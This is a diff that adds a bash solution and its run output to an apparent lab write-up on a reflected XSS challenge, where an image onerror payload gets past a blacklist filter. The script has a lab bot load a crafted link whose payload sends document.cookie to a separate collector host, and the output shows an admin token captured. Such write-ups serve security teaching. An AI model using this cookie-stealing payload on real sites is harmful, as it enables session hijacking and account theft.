@@ -116,6 +116,41 @@ $ python3 solves/s12_reflected_xss.py
 
 **Why it works:** Blacklists enumerate bad strings; HTML offers hundreds of ways to run JS. Only context-aware output encoding (`&lt;` for `<` in body context) is reliable.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s12 -->
+_File: `challenges/web/scripts/lab/solves/s12_reflected_xss.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 12 Reflected XSS from a Kali terminal: <script> is stripped, an <img onerror> is not.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; A=http://localhost:5001
+curl -s -X POST $A/reset >/dev/null
+curl -s -G $T/search --data-urlencode 'q=<script>alert(1)</script>' | grep -o 'results for.\{0,60\}' | head -1
+curl -s -G $T/search --data-urlencode 'q=<img src=x onerror=alert(1)>' | grep -o '<img src=x onerror=alert(1)>' | head -1
+payload="<img src=x onerror=\"location='$A/collect?c='+encodeURIComponent(document.cookie)\">"
+curl -s -G $T/bot/visit --data-urlencode demo=12 --data-urlencode "url=$T/search?q=$(jq -rn --arg p "$payload" '$p|@uri')" | jq -c .
+sleep 1; curl -s $A/log | jq -c '.[] | .args' | tee /tmp/wk/w12
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w12 | head -1)"
+```
+<!-- END demo-kali s12 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s12 -->
+```text
+$ bash solves/s12_reflected_xss.sh
+results for: alert(1)</p></body></html>
+<img src=x onerror=alert(1)>
+{"bot":"visited"}
+{"c":"admin_token=FLAG{case_sensitive_filters_fail}"}
+[+] FLAG: FLAG{case_sensitive_filters_fail}
+```
+<!-- END demo-kali-output s12 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
